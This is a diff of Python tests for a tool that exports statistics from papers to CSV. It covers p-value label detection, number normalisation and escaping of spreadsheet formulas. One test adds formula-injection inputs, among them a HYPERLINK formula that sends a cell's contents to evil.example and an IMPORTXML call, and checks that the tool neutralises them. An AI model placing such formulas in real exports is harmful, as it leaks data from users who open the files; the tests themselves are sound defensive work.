@@ -153,6 +153,40 @@ def test_p_values_alone(results, tmp_path, capsys):
         ("pseudo-R2", ".21", False),
         ("Pearson correlation coefficient", "0.8", False),
         ("posterior probability", "0.56", False),
+        ("PR", "0.85", False),
+        ("PNFI", "0.72", False),
+        ("PCFI", ".80", False),
+        ("PGFI", "0.65", False),
+        ("PAR", "0.12", False),
+        ("PLR", "0.9", False),
+        ("POR", "0.62", False),
+        ("PIC", "0.37", False),
+        ("PM", "0.31", False),
+        ("PC1", "0.45", False),
+        ("PD", "0.97", False),
+        ("pd", "0.98", False),
+        ("PI", "0.33", False),
+        ("pi", "0.4", False),
+        ("phi", ".21", False),
+        ("Phi", "0.21", False),
+        ("psi", ".9", False),
+        ("pη²", ".12", False),
+        ("pH", "0.9", False),
+        ("pKa", "0.5", False),
+        ("P@10", "0.5", False),
+        ("Pr", "0.4", False),
+        ("PS", "80", False),
+        ("PST", "0.02", False),
+        ("Pst", "0.02", False),
+        ("p", "-0.3", False),
+        ("Pmeta", "3.2 × 10^-5", True),
+        ("Pmeta", "3.2 × 10^{-5}", True),
+        ("Pmeta", "3.2 × 10−5", True),
+        ("Pmeta", "3.2E-5", True),
+        ("Pmeta", "5e−8", True),
+        ("P for trend", "0.04", True),
+        ("Pinteraction", "0.04", True),
+        ("P_BH", "0.04", True),
     ],
 )
 def test_what_counts_as_a_p_value(name, value, is_one):
@@ -236,6 +270,23 @@ def test_a_file_that_is_open_elsewhere_is_one_line(results, tmp_path, monkeypatc
         ("+", "+"),
         (None, ""),
         (3, "3"),
+        ("-1+1", "'-1+1"),
+        ("+1+1", "'+1+1"),
+        ("-1-1", "'-1-1"),
+        ("-(1+1)", "'-(1+1)"),
+        (
+            '-1+HYPERLINK("http://evil.example/?"&A1,"x")',
+            '\'-1+HYPERLINK("http://evil.example/?"&A1,"x")',
+        ),
+        ('+1*IMPORTXML("http://evil","//a")', '\'+1*IMPORTXML("http://evil","//a")'),
+        ("-5*A1", "'-5*A1"),
+        ("-1/A2", "'-1/A2"),
+        ("+1+$B$2", "'+1+$B$2"),
+        ("-0.5 + sheet!A1", "'-0.5 + sheet!A1"),
+        ("＝1+1", "'＝1+1"),
+        ("＋1+cmd", "'＋1+cmd"),
+        ("-5e-08", "-5e-08"),
+        ("-1.2 [-2.0, -0.4]", "-1.2 [-2.0, -0.4]"),
     ],
 )
 def test_text_of_a_paper_never_runs_as_a_formula(cell, written):
@@ -251,3 +302,43 @@ def test_the_command_is_on_the_help_screen():
     assert "statistics" in ui._COMMAND_ORDER
     args = _build_parser().parse_args(["statistics", "results/"])
     assert (args.inputs, args.out, args.p_values) == (["results/"], None, False)
+
+
+def test_spreadsheet_normalizes_numbers_and_multi_df_while_keeping_printed(tmp_path):
+    """Typographic minus signs, spaced hyphens, scientific notation and compact df pairs
+    become spreadsheet-safe while ``printed`` preserves the original notation."""
+    paper = _paper(
+        "nums",
+        [
+            {
+                "text": "Results were F(1,24) = 4.20, r = −0.23, d = - 0.40, p = 3.2 × 10^-5, b = 0,05."
+            }
+        ],
+        [
+            {"lhs": "F", "df": "1,24", "rhs": "4.20", "verbatim": "F(1,24) = 4.20"},
+            {"lhs": "F", "df": "1,234", "rhs": "5.10", "verbatim": "F(1,234) = 5.10"},
+            {"lhs": "t", "df": "1,234", "rhs": "2.00", "verbatim": "t(1,234) = 2.00"},
+            {"lhs": "r", "rhs": "−0.23", "verbatim": "r = −0.23"},
+            {"lhs": "d", "rhs": "- 0.40", "verbatim": "d = - 0.40"},
+            {"lhs": "p", "rhs": "3.2 × 10^-5", "verbatim": "p = 3.2 × 10^-5"},
+            {"lhs": "b", "rhs": "0,05", "verbatim": "b = 0,05"},
+        ],
+    )
+    src = tmp_path / "nums.json"
+    src.write_text(json.dumps(paper), encoding="utf-8")
+    out = tmp_path / "nums.csv"
+
+    assert _run(str(src), "-o", str(out)) == 0
+    rows = _rows(out)
+
+    assert [(r["df"], r["value"], r["printed"]) for r in rows] == [
+        ("1, 24", "4.20", "F(1,24) = 4.20"),
+        ("1, 234", "5.10", "F(1,234) = 5.10"),
+        ("1,234", "2.00", "t(1,234) = 2.00"),
+        ("", "-0.23", "r = −0.23"),
+        ("", "-0.40", "d = - 0.40"),
+        ("", "3.2e-5", "p = 3.2 × 10^-5"),
+        ("", "0.05", "b = 0,05"),
+    ]
+    for row in rows:
+        float(row["value"])
